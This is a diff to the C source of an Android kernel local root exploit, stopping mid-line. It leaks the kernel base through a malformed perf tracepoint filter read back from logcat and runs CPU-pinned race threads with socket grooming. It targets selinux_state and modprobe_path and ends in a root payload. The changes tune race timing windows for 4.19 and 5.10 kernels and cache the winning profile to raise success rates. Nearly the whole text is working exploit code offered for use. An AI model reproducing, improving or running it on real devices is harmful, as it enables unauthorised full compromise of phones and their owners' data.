@@ -76,6 +76,9 @@
 #ifndef __NR_io_uring_setup
 #define __NR_io_uring_setup 425
 #endif
+#ifndef __NR_close_range
+#define __NR_close_range 436
+#endif
 #ifndef MSG_NOSIGNAL
 #define MSG_NOSIGNAL 0x4000
 #endif
@@ -122,7 +125,12 @@ extern const unsigned char _binary_postex_sh_end[];
 #define SL_RESULT_PATH         "/data/local/tmp/sl_result"
 #define TUNE_CACHE_PATH        "/data/local/tmp/macaron_tune.json"
 #define TUNE_CACHE_SCHEMA      1
-#define TUNE_STAGE_COUNT       4
+#define TUNE_STAGE_COUNT       6
+#define TUNE_FAST_SPINS        7
+#define PHASE2_FOCUS_BROAD_ATTEMPTS  256
+#define PHASE2_FOCUS_NARROW_ATTEMPTS 512
+#define PHASE2_ROTATE_MAIN_ATTEMPTS  512
+#define PHASE2_ROTATE_ALT_ATTEMPTS   128
 
 #define MAX_POOL 2048
 #define MAX_SPRAY 32
@@ -270,17 +278,38 @@ static uint64_t g_launch_cpu_mask;
 static const char *g_profile_source = "target";
 static int g_tune_stage_count = 1;
 static int g_tune_stage_idx;
+static int g_tune_baseline_idx = 0;
 static int g_tune_frozen_stage = -1;
 static uint64_t g_tune_stage_start;
 static uint64_t g_tune_stage_ends[TUNE_STAGE_COUNT];
 static struct tune_stage g_tune_stages[TUNE_STAGE_COUNT];
+static char g_cache_stage[32];
+static char g_cache_stage_display[48];
 static int g_phase1_attempt = -1;
 static uint64_t g_winning_timer_ns;
 static uint64_t g_winning_spin_ns;
+static int g_phase2_expanded;
+static int g_phase2_rotate;
+static int g_phase2_rot_active;
+static int g_phase2_rot_band = -1;
+static uint64_t g_phase2_rot_cycle_start;
+static int g_close_range_bad;
 
 /* optional output tee */
 static int g_log_active;
 static char g_log_path[PATH_MAX];
+
+struct perf_stats {
+	uint64_t attempts;
+	uint64_t step_attempts;
+	uint64_t socket_ticks;
+	uint64_t groom_ticks;
+	uint64_t race_ticks;
+	uint64_t close_ticks;
+	uint64_t cleanup_ticks;
+	uint64_t loop_ticks;
+};
+static struct perf_stats g_perf;
 
 /* race coordination */
 static volatile int g_cur_fd = -1;
@@ -291,6 +320,9 @@ static volatile int g_done_seq;
 static volatile int g_bret;
 static volatile int g_berrno;
 static volatile int g_binder_ready;
+static volatile int g_race_ready;
+static volatile int g_bouncer_ready;
+static volatile int g_closer_ready;
 static volatile int g_race_req;
 static volatile int g_race_done;
 static volatile uint64_t g_spin_ns;
@@ -1073,14 +1105,43 @@ static uint64_t tune_spin_last(uint64_t base, uint64_t step, uint64_t period)
 	return base + (period - 1) * step;
 }
 
+static double perf_avg_us(uint64_t ticks, uint64_t count)
+{
+	if (!count || !g_freq)
+		return 0.0;
+	return ((double)ticks / (double)count) * 1e6 / (double)g_freq;
+}
+
+static void perf_report(const char *tag)
+{
+	if (!g_verbose || g_perf.attempts == 0)
+		return;
+	printf("[*] perf %s: attempts=%llu avg_us total=%.1f socket=%.1f "
+	       "groom=%.1f race=%.1f close=%.1f cleanup=%.1f (stepped=%llu)\n",
+	       tag,
+	       (unsigned long long)g_perf.attempts,
+	       perf_avg_us(g_perf.loop_ticks, g_perf.attempts),
+	       perf_avg_us(g_perf.socket_ticks, g_perf.step_attempts),
+	       perf_avg_us(g_perf.groom_ticks, g_perf.step_attempts),
+	       perf_avg_us(g_perf.race_ticks, g_perf.step_attempts),
+	       perf_avg_us(g_perf.close_ticks, g_perf.step_attempts),
+	       perf_avg_us(g_perf.cleanup_ticks, g_perf.attempts),
+	       (unsigned long long)g_perf.step_attempts);
+}
+
+static void tune_apply_profile(const struct tune_stage *s)
+{
+	g_timeout_ns = s->timer_ns;
+	g_spin_base_ns = s->spin_base_ns;
+	g_spin_step_ns = s->spin_step_ns;
+	g_spin_period = s->spin_period;
+}
+
 static void tune_apply_stage(int idx)
 {
 	if (idx < 0 || idx >= g_tune_stage_count)
 		idx = 0;
-	g_timeout_ns = g_tune_stages[idx].timer_ns;
-	g_spin_base_ns = g_tune_stages[idx].spin_base_ns;
-	g_spin_step_ns = g_tune_stages[idx].spin_step_ns;
-	g_spin_period = g_tune_stages[idx].spin_period;
+	tune_apply_profile(&g_tune_stages[idx]);
 	g_tune_stage_idx = idx;
 }
 
@@ -1111,38 +1172,130 @@ static void tune_announce_stage(int idx)
 	       (unsigned long long)(g_close_delay_ns / 1000ULL), g_spray);
 }
 
+static int tune_is_legacy_419(void)
+{
+	return !g_t.feature_cfi && !g_t.feature_io_uring;
+}
+
+static int tune_profile_broad(const struct tune_stage *s)
+{
+	return s->spin_period >= 32 || s->timer_ns >= 4000 ||
+	       s->spin_base_ns >= 3000;
+}
+
+static uint64_t tune_budget_pct(uint64_t total, uint64_t pct, uint64_t cap)
+{
+	uint64_t v = total * pct / 100;
+
+	if (v < 1)
+		v = 1;
+	if (cap && v > cap)
+		v = cap;
+	return v;
+}
+
+/*
+ * Build the low-spin fast band.  Measured 5.10 units all win in the first
+ * seven values of the target window.  A cache winner in that prefix expands
+ * the band just enough to include the adjacent focus values; a winner
+ * outside it means this unit needed a different part of the window, so focus
+ * the fast band on the winner.  Return 0 when the baseline window is already
+ * narrow enough that a fast stage would add nothing.
+ */
+static int tune_make_fast_stage(const struct tune_stage *baseline,
+				struct tune_stage *fast)
+{
+	uint64_t step = baseline->spin_step_ns ? baseline->spin_step_ns : 25;
+
+	if (baseline->spin_period <= TUNE_FAST_SPINS)
+		return 0;
+	if (g_cache_loaded && g_winning_spin_ns &&
+	    g_winning_timer_ns >= 100 && g_winning_timer_ns <= 1000000) {
+		uint64_t base_last = tune_spin_last(baseline->spin_base_ns,
+						    step, baseline->spin_period);
+		uint64_t default_period = TUNE_FAST_SPINS;
+		uint64_t fast_last_default;
+		uint64_t off = step > UINT64_MAX / 2 ? UINT64_MAX : 2 * step;
+		uint64_t fb = g_winning_spin_ns >= off ?
+			      g_winning_spin_ns - off : 0;
+		uint64_t flast = sat_add_u64(g_winning_spin_ns, off);
+
+		fast_last_default = tune_spin_last(baseline->spin_base_ns,
+						   step, default_period);
+		if (g_winning_timer_ns == baseline->timer_ns &&
+		    g_winning_spin_ns >= baseline->spin_base_ns &&
+		    g_winning_spin_ns <= fast_last_default) {
+			uint64_t ubase = baseline->spin_base_ns;
+			uint64_t ulast = fast_last_default;
+			uint64_t uperiod;
+
+			if (fb < ubase)
+				ubase = fb;
+			if (ubase < baseline->spin_base_ns)
+				ubase = baseline->spin_base_ns;
+			if (flast > ulast)
+				ulast = flast;
+			if (ulast > base_last)
+				ulast = base_last;
+			if (ulast < ubase)
+				ulast = ubase;
+			uperiod = (ulast - ubase) / step + 1;
+			if (uperiod < baseline->spin_period) {
+				*fast = (struct tune_stage){
+					"fast-spin", baseline->timer_ns, ubase,
+					step, uperiod
+				};
+				return 1;
+			}
+			return 0;
+		}
+		*fast = (struct tune_stage){
+			"fast-spin", g_winning_timer_ns, fb, step, 5
+		};
+		return 1;
+	}
+	*fast = (struct tune_stage){
+		"fast-spin", baseline->timer_ns, baseline->spin_base_ns,
+		step, TUNE_FAST_SPINS
+	};
+	return 1;
+}
+
 static void tune_setup_stages(int auto_stages)
 {
-	struct tune_stage *s0 = &g_tune_stages[0];
+	struct tune_stage baseline, fast, wide, lt, ltw, ltprobe;
 	uint64_t total, step, base_high, low, high, cap, period;
 	uint64_t b1, b2, b3;
+	int have_fast, n;
 
 	memset(g_tune_stages, 0, sizeof(g_tune_stages));
-	s0->name = "baseline";
-	s0->timer_ns = g_timeout_ns;
-	s0->spin_base_ns = g_spin_base_ns;
-	s0->spin_step_ns = g_spin_step_ns;
-	s0->spin_period = g_spin_period;
+	baseline = (struct tune_stage){
+		"baseline", g_timeout_ns, g_spin_base_ns, g_spin_step_ns,
+		g_spin_period
+	};
 	g_tune_stage_count = 1;
 	g_tune_stage_idx = 0;
+	g_tune_baseline_idx = 0;
 	g_tune_stage_start = 0;
 	g_tune_frozen_stage = -1;
 	if (!auto_stages || g_max_attempts < 4) {
+		g_tune_stages[0] = baseline;
 		g_tune_stage_ends[0] =
 			g_max_attempts > 0 ? (uint64_t)g_max_attempts : 0;
 		return;
 	}
 
-	/* Stage 1: widen the spin window while keeping the baseline timer. */
-	step = g_spin_step_ns ? g_spin_step_ns : 25;
-	base_high = g_spin_base_ns;
-	if (g_spin_period > 1 && g_spin_step_ns > 0 &&
-	    (g_spin_period - 1) <=
-		    (UINT64_MAX - g_spin_base_ns) / g_spin_step_ns)
-		base_high += (g_spin_period - 1) * g_spin_step_ns;
-	low = g_spin_base_ns > 1500 ? g_spin_base_ns - 1500 : 0;
+	/* Wide-spin fallback: widen around the full target/cache window. */
+	step = baseline.spin_step_ns ? baseline.spin_step_ns : 25;
+	base_high = baseline.spin_base_ns;
+	if (baseline.spin_period > 1 && baseline.spin_step_ns > 0 &&
+	    (baseline.spin_period - 1) <=
+		    (UINT64_MAX - baseline.spin_base_ns) /
+			    baseline.spin_step_ns)
+		base_high += (baseline.spin_period - 1) * baseline.spin_step_ns;
+	low = baseline.spin_base_ns > 1500 ? baseline.spin_base_ns - 1500 : 0;
 	high = sat_add_u64(base_high, 500);
-	cap = sat_add_u64(g_timeout_ns, 500);
+	cap = sat_add_u64(baseline.timer_ns, 500);
 	if (high > cap)
 		high = cap;
 	if (high < low)
@@ -1152,8 +1305,8 @@ static void tune_setup_stages(int auto_stages)
 		period = 1;
 	if (period > 1024)
 		period = 1024;
-	g_tune_stages[1] = (struct tune_stage){
-		"wide-spin", g_timeout_ns, low, step, period
+	wide = (struct tune_stage){
+		"wide-spin", baseline.timer_ns, low, step, period
 	};
 	/*
 	 * The long-timer stages cover the 4.19 family (the validated Q2 window
@@ -1161,13 +1314,15 @@ static void tune_setup_stages(int auto_stages)
 	 * timer base with a large spin window.  They leave pool/scans/spray and
 	 * all target offsets untouched.
 	 */
-	g_tune_stages[2] = (struct tune_stage){
+	ltprobe = (struct tune_stage){
+		"long-timer-probe", 8000, 6000, 25, 13
+	};
+	lt = (struct tune_stage){
 		"long-timer", 8000, 4000, 25, 169
 	};
-	g_tune_stages[3] = (struct tune_stage){
+	ltw = (struct tune_stage){
 		"long-timer-wide", 8000, 2000, 25, 249
 	};
-	g_tune_stage_count = TUNE_STAGE_COUNT;
 
 	total = (uint64_t)g_max_attempts;
 	b1 = total * 15 / 100;
@@ -1186,6 +1341,123 @@ static void tune_setup_stages(int auto_stages)
 		if (b1 >= b2)
 			b1 = b2 - 1;
 	}
+
+	/*
+	 * A broad cached/target profile (wide-spin or long-timer) is already
+	 * the profile this unit needed.  Start with it directly; do not
+	 * re-walk a narrow baseline before it.
+	 */
+	if (tune_profile_broad(&baseline)) {
+		if (g_cache_loaded) {
+			if (g_cache_stage[0])
+				snprintf(g_cache_stage_display,
+					 sizeof(g_cache_stage_display),
+					 "cached-%s", g_cache_stage);
+			else
+				snprintf(g_cache_stage_display,
+					 sizeof(g_cache_stage_display),
+					 "cached-profile");
+			baseline.name = g_cache_stage_display;
+		}
+		g_tune_stages[0] = baseline;
+		g_tune_stages[1] = wide;
+		g_tune_stages[2] = lt;
+		g_tune_stages[3] = ltw;
+		g_tune_stage_count = 4;
+		g_tune_baseline_idx = 0;
+		g_tune_stage_ends[0] = b1;
+		g_tune_stage_ends[1] = b2;
+		g_tune_stage_ends[2] = b3;
+		g_tune_stage_ends[3] = total;
+		return;
+	}
+
+	have_fast = tune_make_fast_stage(&baseline, &fast);
+
+	/*
+	 * 4.19 (no CFI/io_uring) is high-variance: its effective spin changes
+	 * across boots and often lies outside the default 1700..2200 band.
+	 * The validated family profile is timer=8000, spin=6000..6300, while
+	 * other units win in a wide timer=2000 band.  Probe both early, then
+	 * keep broad long-timer windows and the full target band as fallbacks.
+	 * This avoids burning the whole 30k baseline budget before reaching the
+	 * wide/long-timer stages.
+	 */
+	if (tune_is_legacy_419()) {
+		if (total >= 6) {
+			uint64_t c_probe = tune_budget_pct(total, 1, 1024);
+			uint64_t c_fast = have_fast ?
+					  tune_budget_pct(total, 2, 4096) : 0;
+			uint64_t c_wide = tune_budget_pct(total, 10, 20000);
+			uint64_t c_lt = tune_budget_pct(total, 30, 0);
+			uint64_t c_ltw = tune_budget_pct(total, 20, 0);
+			uint64_t used = c_probe + c_fast + c_wide + c_lt + c_ltw;
+
+			if (used < total) {
+				uint64_t cum = 0;
+
+				n = 0;
+				g_tune_stages[n] = ltprobe;
+				cum += c_probe;
+				g_tune_stage_ends[n++] = cum;
+				if (have_fast) {
+					g_tune_stages[n] = fast;
+					cum += c_fast;
+					g_tune_stage_ends[n++] = cum;
+				}
+				g_tune_stages[n] = wide;
+				cum += c_wide;
+				g_tune_stage_ends[n++] = cum;
+				g_tune_stages[n] = lt;
+				cum += c_lt;
+				g_tune_stage_ends[n++] = cum;
+				g_tune_stages[n] = ltw;
+				cum += c_ltw;
+				g_tune_stage_ends[n++] = cum;
+				g_tune_baseline_idx = n;
+				g_tune_stages[n] = baseline;
+				g_tune_stage_ends[n++] = total;
+				g_tune_stage_count = n;
+				return;
+			}
+		}
+		have_fast = 0;
+	}
+
+	/*
+	 * 5.10: the measured winners sit in the low seven spin values.  Give
+	 * that fast band the first 10% of the attempt budget, keep the full
+	 * baseline band for the remaining 5% of the original 15% baseline
+	 * allocation, then use the original wide/long fallbacks.  If the fast
+	 * band is wrong, total attempts before the wide stage are unchanged.
+	 */
+	if (have_fast) {
+		uint64_t fast_end = tune_budget_pct(total, 10, 0);
+
+		if (fast_end < b1) {
+			g_tune_stages[0] = fast;
+			g_tune_stages[1] = baseline;
+			g_tune_stages[2] = wide;
+			g_tune_stages[3] = lt;
+			g_tune_stages[4] = ltw;
+			g_tune_stage_count = 5;
+			g_tune_baseline_idx = 1;
+			g_tune_stage_ends[0] = fast_end;
+			g_tune_stage_ends[1] = b1;
+			g_tune_stage_ends[2] = b2;
+			g_tune_stage_ends[3] = b3;
+			g_tune_stage_ends[4] = total;
+			return;
+		}
+	}
+
+	/* Original four-stage ladder (target/cache baseline first). */
+	g_tune_stages[0] = baseline;
+	g_tune_stages[1] = wide;
+	g_tune_stages[2] = lt;
+	g_tune_stages[3] = ltw;
+	g_tune_stage_count = 4;
+	g_tune_baseline_idx = 0;
 	g_tune_stage_ends[0] = b1;
 	g_tune_stage_ends[1] = b2;
 	g_tune_stage_ends[2] = b3;
@@ -1218,8 +1490,10 @@ static int load_tune_cache(void)
 	char kernel[96] = {0};
 	char reclaim[32] = {0};
 	char cpus[64] = {0};
+	char stage_name[32] = {0};
 	uint64_t schema = 0, uid = 0, mask = 0;
 	uint64_t timer = 0, sbase = 0, sstep = 0, speriod = 0;
+	uint64_t win_timer = 0, win_spin = 0;
 	uint64_t del_us = 0, pool = 0, scans = 0, spray = 0;
 	char *end = NULL;
 	const char *why = NULL;
@@ -1312,6 +1586,33 @@ static int load_tune_cache(void)
 	g_pool_n = (int)pool;
 	g_scans = (int)scans;
 	g_spray = (int)spray;
+	/* Optional fields from newer caches: the measured Phase 1 winner. */
+	if (cache_get_u64(json, "winning_timer_ns", &win_timer) != 0)
+		win_timer = 0;
+	if (cache_get_u64(json, "winning_spin_ns", &win_spin) != 0)
+		win_spin = 0;
+	if (win_timer < 100 || win_timer > 1000000 || win_spin > 2000000) {
+		win_timer = 0;
+		win_spin = 0;
+	}
+	g_winning_timer_ns = win_timer;
+	g_winning_spin_ns = win_spin;
+	if (json_get(json, "stage", stage_name, sizeof(stage_name)) == 0) {
+		size_t j;
+		int valid = 1;
+
+		for (j = 0; stage_name[j]; j++) {
+			unsigned char c = (unsigned char)stage_name[j];
+
+			if (c < 0x20 || c > 0x7e) {
+				valid = 0;
+				break;
+			}
+		}
+		if (valid && stage_name[0])
+			snprintf(g_cache_stage, sizeof(g_cache_stage), "%s",
+				 stage_name);
+	}
 	g_cache_loaded = 1;
 	printf("[+] tuning cache loaded: %s (timer_ns=%llu spin=%llu..%llu "
 	       "step=%llu period=%llu pool=%llu scans=%llu delay_us=%llu "
@@ -1325,6 +1626,13 @@ static int load_tune_cache(void)
 	       (unsigned long long)scans,
 	       (unsigned long long)del_us,
 	       (unsigned long long)spray);
+	if (g_verbose && g_cache_stage[0])
+		printf("[*] cached winning stage: %s\n", g_cache_stage);
+	if (g_verbose && g_winning_spin_ns)
+		printf("[*] cached Phase 1 winner: timer_ns=%llu spin_ns=%llu "
+		       "(fast-spin focus)\n",
+		       (unsigned long long)g_winning_timer_ns,
+		       (unsigned long long)g_winning_spin_ns);
 	free(json);
 	return 0;
 
@@ -1349,6 +1657,17 @@ static int save_tune_cache(void)
 		return 0;
 	if (idx < 0 || idx >= g_tune_stage_count)
 		idx = 0;
+	/*
+	 * If a run hit in the fast-spin band, save the full baseline band and
+	 * the winning spin.  The next run will then re-derive its fast band
+	 * from the winner while keeping the full baseline as fallback.
+	 */
+	if (g_tune_stage_count > 1 &&
+	    g_tune_stages[idx].name &&
+	    strcmp(g_tune_stages[idx].name, "fast-spin") == 0 &&
+	    g_tune_baseline_idx >= 0 &&
+	    g_tune_baseline_idx < g_tune_stage_count)
+		idx = g_tune_baseline_idx;
 	ws = &g_tune_stages[idx];
 	if (ws->name)
 		stage = ws->name;
@@ -1613,17 +1932,37 @@ static int read_enforce(void)
 /* KASLR leak through the malformed perf tracepoint filter             */
 /* ------------------------------------------------------------------ */
 
+static int read_kaslr_from_logcat(const char *needle, uint64_t *out)
+{
+	FILE *fp = popen("logcat -b kernel -d -t 400 2>/dev/null", "r");
+	char line[2048];
+	unsigned long long v;
+	uint64_t found = 0;
+
+	if (!fp)
+		return -1;
+	while (fgets(line, sizeof(line), fp)) {
+		char *p = strstr(line, needle);
+
+		if (p && sscanf(p + strlen(needle), "%llx", &v) == 1)
+			found = (uint64_t)v;
+	}
+	pclose(fp);
+	if (!found)
+		return 0;
+	*out = found;
+	return 1;
+}
+
 static int leak_kaslr(void)
 {
 	struct perf_event_attr pe;
 	char *filter = NULL;
-	FILE *fp = NULL;
-	char line[2048];
 	char needle[16];
 	uint64_t x28 = 0;
-	unsigned long long v;
 	int id, fd, i, len, pos;
 	int rc;
+	int attempt;
 
 	id = read_int_file("/sys/kernel/tracing/events/sched/sched_switch/id");
 	if (id < 0)
@@ -1663,23 +2002,22 @@ static int leak_kaslr(void)
 	(void)rc;
 	close(fd);
 	free(filter);
-	usleep(120000);
-
-	fp = popen("logcat -b kernel -d -t 400 2>/dev/null", "r");
-	if (!fp) {
-		fprintf(stderr, "[-] popen(logcat) failed\n");
-		return -1;
-	}
 	snprintf(needle, sizeof(needle), "%s:", g_t.kaslr_leak_register);
-	while (fgets(line, sizeof(line), fp)) {
-		char *p = strstr(line, needle);
-
-		if (p && sscanf(p + strlen(needle), "%llx", &v) == 1)
-			x28 = (uint64_t)v;
+	for (attempt = 1; attempt <= 8; attempt++) {
+		usleep(attempt == 1 ? 10000 : 20000);
+		rc = read_kaslr_from_logcat(needle, &x28);
+		if (rc > 0)
+			break;
+		if (rc < 0) {
+			fprintf(stderr, "[-] popen(logcat) failed\n");
+			return -1;
+		}
 	}
-	pclose(fp);
-	if (!x28) {
-		fprintf(stderr, "[-] failed to parse x28 from kernel log\n");
+	if (g_verbose)
+		printf("[*] KASLR logcat attempts=%d\n", attempt);
+	if (attempt > 8 || !x28) {
+		fprintf(stderr, "[-] failed to parse %s from kernel log\n",
+			g_t.kaslr_leak_register);
 		return -1;
 	}
 	g_kbase = x28 - g_t.ctype;
@@ -1884,6 +2222,8 @@ static void *race_thread(void *arg)
 	(void)arg;
 	pin_cpu(5);
 	setpriority(PRIO_PROCESS, 0, 19);
+	__sync_synchronize();
+	g_race_ready = 1;
 	for (;;) {
 		int fd, seq;
 		uint64_t to_ns;
@@ -1928,6 +2268,8 @@ static void *bouncer_thread(void *arg)
 	(void)arg;
 	pin_cpu(4);
 	setpriority(PRIO_PROCESS, 0, 0);
+	__sync_synchronize();
+	g_bouncer_ready = 1;
 	while (!g_stop) {
 		int fd;
 		int v;
@@ -2002,6 +2344,8 @@ static void *closer_thread(void *arg)
 			}
 		}
 	}
+	__sync_synchronize();
+	g_closer_ready = 1;
 	for (;;) {
 		int fd, count, i;
 		uint64_t delay, t0;
@@ -2520,8 +2864,10 @@ static int make_attempt(int attempt)
 	socklen_t sl = sizeof(sa);
 	int req, seq;
 	uint64_t t0, lim;
+	uint64_t t_start, t_sockets, t_groom, t_race, t_close;
 	unsigned int bc;
 
+	t_start = rd_cnt();
 	if (n > MAX_POOL)
 		n = MAX_POOL;
 	for (i = 0; i < n; i++) {
@@ -2538,6 +2884,7 @@ static int make_attempt(int attempt)
 		return -1;
 	}
 	n = i;
+	t_sockets = rd_cnt();
 	victim = pool[n / 2];
 	if (attach_nlattr_filter(victim, g_scans) != 0) {
 		fprintf(stderr, "[!] filter attach errno=%d\n", errno);
@@ -2545,10 +2892,38 @@ static int make_attempt(int attempt)
 			close(pool[i]);
 		return -1;
 	}
-	for (i = 0; i < n; i++) {
-		if (pool[i] != victim)
-			close(pool[i]);
+	{
+		int used_range = 0;
+
+		if (!g_close_range_bad && n >= 4) {
+			int first = pool[0];
+			int last = pool[n - 1];
+			int contiguous = victim > first && victim < last;
+
+			for (i = 1; i < n && contiguous; i++) {
+				if (pool[i] != first + i)
+					contiguous = 0;
+			}
+			if (contiguous) {
+				if (syscall(__NR_close_range, (unsigned int)first,
+					    (unsigned int)(victim - 1), 0) != 0 ||
+				    syscall(__NR_close_range,
+					    (unsigned int)(victim + 1),
+					    (unsigned int)last, 0) != 0) {
+					g_close_range_bad = 1;
+				} else {
+					used_range = 1;
+				}
+			}
+		}
+		if (!used_range) {
+			for (i = 0; i < n; i++) {
+				if (pool[i] != victim)
+					close(pool[i]);
+			}
+		}
 	}
+	t_groom = rd_cnt();
 
 	g_bfd = victim;
 	g_cur_fd = victim;
@@ -2571,6 +2946,7 @@ static int make_attempt(int attempt)
 	while (g_race_done != req && rd_cnt() - t0 < lim)
 		__asm__ volatile("nop" ::: "memory");
 	g_cur_fd = -1;
+	t_race = rd_cnt();
 	if (g_race_done != req || g_bret != 0) {
 		close(victim);
 		return 0;
@@ -2616,6 +2992,14 @@ static int make_attempt(int attempt)
 		return -1;
 	}
 
+	t_close = rd_cnt();
+	if (g_verbose) {
+		g_perf.socket_ticks += t_sockets - t_start;
+		g_perf.groom_ticks += t_groom - t_sockets;
+		g_perf.race_ticks += t_race - t_groom;
+		g_perf.close_ticks += t_close - t_race;
+		g_perf.step_attempts++;
+	}
 	return 0;
 }
 
@@ -2968,8 +3352,9 @@ static int finish_with_root_payload(void)
 {
 	/*
 	 * Persist a tuning profile only once root is actually established.
-	 * --tune always saves; a normal run saves only if it had to fall back
-	 * past the baseline stage.  A failed sweep never touches the old cache.
+	 * --tune always saves; a normal run saves when it did not hit in the
+	 * first timing stage (so it can learn a better per-unit profile).
+	 * A failed sweep never touches the old cache.
 	 */
 	if (!g_no_cache && (g_tune || g_tune_stage_idx > 0)) {
 		if (save_tune_cache() != 0)
@@ -2988,7 +3373,8 @@ static void usage(const char *p)
 		"usage: %s [-t <target.json|targets_dir>] [-a attempts] [-n pool] [-s scans]\n"
 		"          [-d delay_us] [-S spin_base] [-W spin_step] [-P spin_period]\n"
 		"          [-r spray] [-v] [--tune] [--no-cache] [-l FILE|--log FILE]\n"
-		"          [--auto-log] [-M|--magisk] [-c cmd] [-R] [-k kbase_hex] [-u uid]\n"
+		"          [--auto-log] [--phase2-rotate] [-M|--magisk] [-c cmd] [-R]\n"
+		"          [-k kbase_hex] [-u uid]\n"
 		"          [--reclaim auto|io_uring|af_unix]\n"
 		"\n"
 		"  -t  target JSON file, or a directory of target JSONs (a directory is\n"
@@ -3003,6 +3389,9 @@ static void usage(const char *p)
 		"                 the target/CLI baseline, and save the winning profile to\n"
 		"                 " TUNE_CACHE_PATH " after root.\n"
 		"  --no-cache     do not load or save the tuning cache.\n"
+		"  --phase2-rotate  experimental 4.19 Phase 2 fallback: after the focus\n"
+		"                 tail, alternate the winning wide band with the\n"
+		"                 long-timer profile (timer 8000, spin 6000..6300).\n"
 		"  -l, --log FILE tee all output (stdout+stderr and root-shell output) to FILE.\n"
 		"  --auto-log     tee all output to a timestamped file under /data/local/tmp;\n"
 		"                 the exact path is printed by the tool.\n"
@@ -3029,6 +3418,7 @@ int main(int argc, char **argv)
 		const char *log_path;
 		const char *run_cmd;
 		int auto_log, verbose, magisk, reboot, tune, no_cache;
+		int phase2_rotate;
 		int max_attempts, pool, scans, spray, drop_uid;
 		int has_max_attempts, has_pool, has_scans, has_spray;
 		int manual_timing;
@@ -3048,8 +3438,10 @@ int main(int argc, char **argv)
 	int auto_stages;
 	const char *target_arg = NULL;
 	const char *cache_mode;
+	uint64_t t_proc0, t_leak0, t_leak1, t_sleep0, t_sleep1;
 	char auto_log_path[PATH_MAX] = {0};
 
+	t_proc0 = rd_cnt();
 	setvbuf(stdout, NULL, _IONBF, 0);
 	if (capture_launch_context() != 0)
 		return 1;
@@ -3126,6 +3518,8 @@ int main(int argc, char **argv)
 			cli.tune = 1;
 		} else if (!strcmp(a, "--no-cache")) {
 			cli.no_cache = 1;
+		} else if (!strcmp(a, "--phase2-rotate")) {
+			cli.phase2_rotate = 1;
 		} else if ((!strcmp(a, "-l") || !strcmp(a, "--log")) &&
 			   i + 1 < argc) {
 			cli.log_path = argv[++i];
@@ -3147,6 +3541,7 @@ int main(int argc, char **argv)
 	g_verbose = cli.verbose;
 	g_tune = cli.tune;
 	g_no_cache = cli.no_cache;
+	g_phase2_rotate = cli.phase2_rotate;
 	if (cli.log_path)
 		start_log_tee(cli.log_path);
 	else if (cli.auto_log) {
@@ -3155,9 +3550,9 @@ int main(int argc, char **argv)
 	}
 	if (g_verbose) {
 		printf("[*] launch: uid=%d cpus_allowed=%#llx verbose=1 tune=%d "
-		       "no_cache=%d\n", (int)g_launch_uid,
+		       "no_cache=%d phase2_rotate=%d\n", (int)g_launch_uid,
 		       (unsigned long long)g_launch_cpu_mask,
-		       g_tune, g_no_cache);
+		       g_tune, g_no_cache, g_phase2_rotate);
 	}
 
 	if (!target_arg) {
@@ -3314,12 +3709,14 @@ int main(int argc, char **argv)
 		printf("[*] dropped to uid=%d gid=%d\n", getuid(), getgid());
 	}
 
+	t_leak0 = rd_cnt();
 	if (cli.kbase_override)
 		g_kbase = cli.kbase_override;
 	else if (leak_kaslr() != 0) {
 		fprintf(stderr, "[-] KASLR leak failed\n");
 		return 1;
 	}
+	t_leak1 = rd_cnt();
 	printf("[*] _text=%#llx selinux_state=%#llx modprobe_path=%#llx "
 	       "sk_data_ready_target=%#llx\n",
 	       (unsigned long long)g_kbase,
@@ -3358,7 +3755,26 @@ int main(int argc, char **argv)
 		fprintf(stderr, "[-] pthread_create failed\n");
 		return 1;
 	}
-	usleep(100000);
+	t_sleep0 = rd_cnt();
+	{
+		uint64_t tw = rd_cnt();
+		uint64_t lim = ns_ticks(200000000ULL);
+
+		while ((!g_binder_ready || !g_race_ready ||
+			!g_bouncer_ready || !g_closer_ready) &&
+		       rd_cnt() - tw < lim)
+			__asm__ volatile("yield" ::: "memory");
+	}
+	t_sleep1 = rd_cnt();
+	if (g_verbose) {
+		printf("[*] startup: total_to_loop=%.1fms kaslr=%.1fms "
+		       "thread_settle=%.1fms workers=%d%d%d%d\n",
+		       (double)ticks_ns(rd_cnt() - t_proc0) / 1e6,
+		       (double)ticks_ns(t_leak1 - t_leak0) / 1e6,
+		       (double)ticks_ns(t_sleep1 - t_sleep0) / 1e6,
+		       g_binder_ready, g_race_ready, g_bouncer_ready,
+		       g_closer_ready);
+	}
 
 	t0 = rd_cnt();
 	if (g_tune_stage_count > 1)
@@ -3367,16 +3783,128 @@ int main(int argc, char **argv)
 		int r;
 		int spin_index;
 		unsigned int bounce_before;
+		uint64_t t_attempt, t_cleanup, t_cleanup_end;
 
 		if (g_phase == 1 && g_tune_frozen_stage < 0 &&
 		    g_tune_stage_count > 1)
 			tune_select_stage(i);
+		if (g_phase == 2 && !g_phase2_expanded && phase2_start >= 0 &&
+		    i >= phase2_start && g_tune_frozen_stage >= 0 &&
+		    g_tune_frozen_stage < g_tune_stage_count) {
+			const struct tune_stage *ws =
+				&g_tune_stages[g_tune_frozen_stage];
+			uint64_t after =
+				(ws->spin_period >= 32 || ws->timer_ns >= 4000 ||
+				 ws->spin_base_ns >= 3000) ?
+				PHASE2_FOCUS_BROAD_ATTEMPTS :
+				PHASE2_FOCUS_NARROW_ATTEMPTS;
+
+			if (ws->spin_period > g_spin_period &&
+			    (uint64_t)(i - phase2_start) >= after) {
+				g_phase2_expanded = 1;
+				if (g_phase2_rotate && ws->timer_ns < 4000 &&
+				    ws->spin_period >= 32) {
+					g_phase2_rot_active = 1;
+					g_phase2_rot_band = -1;
+					g_phase2_rot_cycle_start = (uint64_t)i;
+					printf("[+] phase2 timing rotation enabled: "
+					       "stage %d/%d '%s' main timer_ns=%llu "
+					       "spin=%llu..%llu period=%llu "
+					       "(%d attempts); alt 'long-timer-probe' "
+					       "timer_ns=8000 spin=6000..6300 "
+					       "period=13 (%d attempts)\n",
+					       g_tune_frozen_stage + 1,
+					       g_tune_stage_count, ws->name,
+					       (unsigned long long)ws->timer_ns,
+					       (unsigned long long)ws->spin_base_ns,
+					       (unsigned long long)tune_spin_last(
+						       ws->spin_base_ns,
+						       ws->spin_step_ns,
+						       ws->spin_period),
+					       (unsigned long long)ws->spin_period,
+					       PHASE2_ROTATE_MAIN_ATTEMPTS,
+					       PHASE2_ROTATE_ALT_ATTEMPTS);
+				} else {
+					tune_apply_profile(ws);
+					g_tune_stage_start = (uint64_t)i;
+					printf("[+] phase2 timing fallback: "
+					       "stage %d/%d '%s' timer_ns=%llu "
+					       "spin=%llu..%llu step=%llu "
+					       "period=%llu (after %llu focus "
